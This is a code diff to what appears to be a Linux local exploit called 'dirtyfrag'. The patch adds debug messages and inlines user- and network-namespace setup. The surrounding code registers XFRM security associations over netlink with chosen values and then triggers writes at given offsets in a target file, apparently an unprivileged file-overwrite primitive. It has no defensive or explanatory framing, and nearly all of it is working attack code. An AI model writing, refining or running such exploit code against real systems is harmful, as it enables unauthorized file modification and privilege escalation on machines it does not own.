@@ -164,7 +164,7 @@ static int add_xfrm_sa(int sk, uint32_t spi, uint32_t patch_seqhi) {
         struct nlmsghdr *rh = (struct nlmsghdr *)rbuf;
         if (rh->nlmsg_type == NLMSG_ERROR) {
             struct nlmsgerr *e = NLMSG_DATA(rh);
-            if (e->error) return -1;
+            if (e->error) { fprintf(stderr, "df: NEWSA nlmsg error=%d (%s)\n", -e->error, strerror(-e->error)); return -1; }
         }
     }
     return 0;
@@ -221,11 +221,20 @@ int dirtyfrag_write4_batch(const char *path, struct df_write_req *reqs, int coun
 
     if (child == 0) {
         /* Child: setup namespace, register all SAs, then trigger writes */
-        setup_userns_netns();
+        uid_t ru = getuid(), rg = getgid();
+        if (unshare(CLONE_NEWUSER | CLONE_NEWNET) < 0) { perror("df: unshare"); _exit(1); }
+        if (write_proc("/proc/self/setgroups", "deny") < 0) perror("df: setgroups");
+        {
+            char map[64];
+            snprintf(map, sizeof(map), "0 %u 1", ru);
+            if (write_proc("/proc/self/uid_map", map) < 0) perror("df: uid_map");
+            snprintf(map, sizeof(map), "0 %u 1", rg);
+            if (write_proc("/proc/self/gid_map", map) < 0) perror("df: gid_map");
+        }
         usleep(10000); /* 10ms settle */
 
         int nlsk = socket(AF_NETLINK, SOCK_RAW, NETLINK_XFRM);
-        if (nlsk < 0) _exit(1);
+        if (nlsk < 0) { perror("df: netlink"); _exit(1); }
         struct sockaddr_nl nl = { .nl_family = AF_NETLINK };
         bind(nlsk, (struct sockaddr*)&nl, sizeof(nl));
 
@@ -233,7 +242,7 @@ int dirtyfrag_write4_batch(const char *path, struct df_write_req *reqs, int coun
         for (int i = 0; i < count; i++) {
             uint32_t spi = spi_base + i;
             if (add_xfrm_sa(nlsk, spi, reqs[i].value) < 0) {
-                _exit(2);
+                perror("df: add_xfrm_sa"); _exit(2);
             }
         }
         close(nlsk);
@@ -242,7 +251,7 @@ int dirtyfrag_write4_batch(const char *path, struct df_write_req *reqs, int coun
         for (int i = 0; i < count; i++) {
             uint32_t spi = spi_base + i;
             if (do_one_write(path, reqs[i].offset, spi) < 0) {
-                _exit(3);
+                perror("df: do_one_write"); _exit(3);
             }
         }
         _exit(0);
@@ -251,7 +260,9 @@ int dirtyfrag_write4_batch(const char *path, struct df_write_req *reqs, int coun
     int status;
     waitpid(child, &status, 0);
     spi_base += count;
-    return (WIFEXITED(status) && WEXITSTATUS(status) == 0) ? 0 : -1;
+    if (WIFEXITED(status) && WEXITSTATUS(status) == 0) return 0;
+    fprintf(stderr, "df: child failed status=0x%x exit=%d\n", status, WIFEXITED(status) ? WEXITSTATUS(status) : -1);
+    return -1;
 }
 
 /*
